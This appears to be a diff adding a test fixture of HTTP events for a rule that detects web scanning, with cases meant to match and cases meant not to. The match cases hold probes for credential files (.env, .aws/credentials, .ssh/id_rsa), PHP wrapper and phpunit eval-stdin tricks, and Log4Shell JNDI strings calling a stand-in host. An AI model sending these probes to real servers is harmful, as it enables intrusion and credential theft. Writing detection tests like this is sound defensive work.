@@ -1,0 +1,76 @@
+match:
+  - { class: http_activity, http.method: GET, http.path: "/.env", http.status: 404, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/laravel/.env", http.status: 404, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/.git/config", http.status: 404, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/app/.git/HEAD", http.status: 404, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/.aws/credentials", http.status: 404, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php", http.status: 404, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/boaform/admin/formLogin", http.status: 404, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/HNAP1/", http.status: 404, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/wp-config.php.bak", http.status: 404, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/.ssh/id_rsa", http.status: 404, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/${jndi:ldap://198.51.100.9/a}", http.status: 404, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/.env", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/", http.query: "x=${jndi:ldap://198.51.100.9/a}", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/", http.query: "f=php://input", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/", http.query: "f=php://filter/resource=index", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/", http.query: "-d auto_prepend_file=x", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/", http.query: "s=/index/\\think\\app/invokefunction&function=x", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/", http.status: 200, http.user_agent: "${jndi:ldap://198.51.100.9/a}", src.ip: 203.0.113.7 }
+  # An exclusion holds only for its own parameter, and for no file of PHP.
+  - { class: http_activity, http.method: GET, http.path: "/p.php/search", http.query: "f=php://input&q=", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/search", http.query: "f=php://input&faq=", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/explore", http.query: "f=php://input", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/p.php/explore", http.query: "f=php://input&left=", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/loki/api/v1/labels", http.query: "f=php://input", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/api/ds/query", http.query: "f=php://input", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ocs/v2.php/search/providers/files/search", http.query: "f=php://input", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/src/branch/", http.query: "f=php://input", http.status: 200, src.ip: 203.0.113.7 }
+no_match:
+
+  - { class: http_activity, http.method: GET, http.path: "/", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/docs/.env.example", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/environment", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/wp-config.php", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/alice/app.git/HEAD", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/alice/app.git/config", http.status: 200, src.ip: 203.0.113.7 }
+  # Files that somebody keeps.
+  - { class: http_activity, http.method: GET, http.path: "/alice/a/src/branch/main/.env", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/alice/a/src/commit/5d1f/.env", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/alice/a/src/tag/v1/.env", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/alice/a/raw/branch/main/.env", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/alice/a/blob/main/.env", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/alice/a/blame/branch/main/.env", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/alice/a/tree/main/.env", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/alice/a/commits/branch/main/.env", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/alice/a/_edit/main/.env", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/alice/a/_new/main/.env", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/alice/a/media/branch/main/.env", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/alice/a/contents/.env", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/remote.php/dav/files/alice/docker/.env", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/files/docker/.env", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/api/resources/docker/.env", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/remote.php/dav/files/alice/app/.git/config", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/alice/shop/src/branch/main/vendor/eval-stdin.php", http.status: 200, src.ip: 203.0.113.7 }
+  # Searches for such a text.
+  - { class: http_activity, http.method: GET, http.path: "/explore", http.query: "schemaVersion=1&panes={\"a\":{\"queries\":[{\"expr\":\"{job=\"nginx\"} |= ${jndi:\"}]}}", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/explore", http.query: "panes={\"a\":\"php://input\"}", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/explore", http.query: "left={\"expr\":\"php://filter\"}", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/explore", http.query: "orgId=1&left={\"expr\":\"auto_prepend_file\"}", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/loki/api/v1/query_range", http.query: "query={job=\"nginx\"} |= \"think invokefunction\"", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/loki/api/v1/query_range", http.query: "limit=9&query={job=\"nginx\"} |= \"${jndi:\"", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/api/ds/query", http.query: "ds_type=loki&query={job=\"nginx\"} |= \"php://input\"", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ocs/v2.php/search/providers/files/search", http.query: "term=php://filter", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/ocs/v2.php/search/providers/files/search", http.query: "cursor=1&term=auto_prepend_file", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/search", http.query: "type=&q=think invokefunction", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/", http.query: "q=i think so", http.status: 200, src.ip: 203.0.113.7 }
+  # Ordinary programs ask for these.
+  - { class: http_activity, http.method: GET, http.path: "/cgi-bin/luci/;stok=/login", http.query: "form=auth", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/instances/5d1f/actuator/env", http.status: 200, src.ip: 203.0.113.7 }
+  # Each form of a search.
+  - { class: http_activity, http.method: GET, http.path: "/search/", http.query: "q=php://input", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/search/", http.query: "type=&q=php://input", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/explore/code", http.query: "type=&q=php://input", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/explore/code", http.query: "q=php://input", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/search", http.query: "q=php://input", http.status: 200, src.ip: 203.0.113.7 }
+  - { class: http_activity, http.method: GET, http.path: "/dav/docker/.env", http.status: 200, src.ip: 203.0.113.7 }
